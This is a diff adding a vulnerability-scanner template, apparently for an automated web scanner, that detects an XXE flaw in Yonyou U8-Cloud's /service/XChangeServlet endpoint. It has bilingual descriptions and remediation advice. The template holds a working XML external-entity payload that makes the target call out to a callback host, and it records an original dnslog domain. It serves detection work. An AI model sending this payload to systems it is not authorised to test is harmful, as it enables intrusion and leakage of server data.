@@ -1,0 +1,75 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0324
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /service/XChangeServlet
+    Headers: 'Content-Type: text/xml'
+    PostData: <!DOCTYPE r [<!ELEMENT r ANY ><!ENTITY xxe SYSTEM "http://$oobDomain/mt">]><r><a>&xxe;</a ></r>
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: ""
+    Logic: ""
+    OobWaitMs: 10000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-74
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - yonyou
+Tags:
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友U8-Cloud系统XChangeServlet接口存在XXE漏洞
+    Description: |-
+      用友U8 cloud 聚焦成长型、创新型企业的云 ERP，基于全新的企业互联网应用设计理念，为企业提供集人财物客、产供销于一体的云 ERP 整体解决方案，全面支持多组织业务协同、智能财务，人力服务、构建产业链智造平台，融合用友云服务实现企业互联网资源连接、共享、协同。该系统/service/XChangeServlet接口存在XXE漏洞，攻击者可以在xml中构造恶意命令，会导致服务器数据泄露以及被远控。
+      【判定依据（反连 OOB）】payload 里的反连域名已替换为引擎变量 `$oobDomain`，只要目标真的发起了外连，反连平台就会留下 DNS 命中——这是代码/命令真的执行了的硬证据，不需要回显。
+      【使用前提】任务里必须配置了反连平台；未配置时 `$oobDomain` 为空串，payload 里的域名会变成空域名（无害），本模版判否。
+      【原语料域名】jbiag2.dnslog.cn
+    Solution: 禁止把不可信输入交给代码/命令/表达式执行（反序列化、OGNL/SpEL、JNDI 等）；升级受影响组件；在出口侧限制服务器主动外连（可显著降低此类漏洞的可利用性）。
+    AffectedProducts: 指纹：app="用友-U8-Cloud"
+  en:
+    Name: Yonyou U8-Cloud System XChangeServlet Endpoint XXE Vulnerability
+    Description: |-
+      Yonyou U8 cloud focuses on cloud ERP for growing and innovative enterprises. Based on a brand-new design concept for enterprise internet applications, it provides an integrated cloud ERP solution covering HR, finance, assets, and customers as well as production, supply, and sales, fully supporting multi-organization business collaboration, intelligent finance, and HR services, building an industry-chain smart manufacturing platform, and integrating Yonyou cloud services to connect, share, and collaborate on enterprise internet resources. The /service/XChangeServlet endpoint of this system has an XXE vulnerability; an attacker can craft malicious commands in XML, leading to server data leakage and remote takeover.
+      [Judgment basis (OOB callback)] The callback domain in the payload has been replaced with the engine variable `$oobDomain`. As long as the target actually initiates an outbound connection, the callback platform will record a DNS hit — this is hard evidence that the code/command was really executed, no echo required.
+      [Prerequisites] A callback platform must be configured in the task; when it is not configured, `$oobDomain` is an empty string, the domain in the payload becomes an empty domain (harmless), and this template judges negative.
+      [Original corpus domain] jbiag2.dnslog.cn
+    Solution: Do not feed untrusted input into code/command/expression execution (deserialization, OGNL/SpEL, JNDI, etc.); upgrade affected components; restrict server-initiated outbound connections on the egress side (which can significantly reduce the exploitability of such vulnerabilities).
+    AffectedProducts: 'Fingerprint: app="用友-U8-Cloud"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
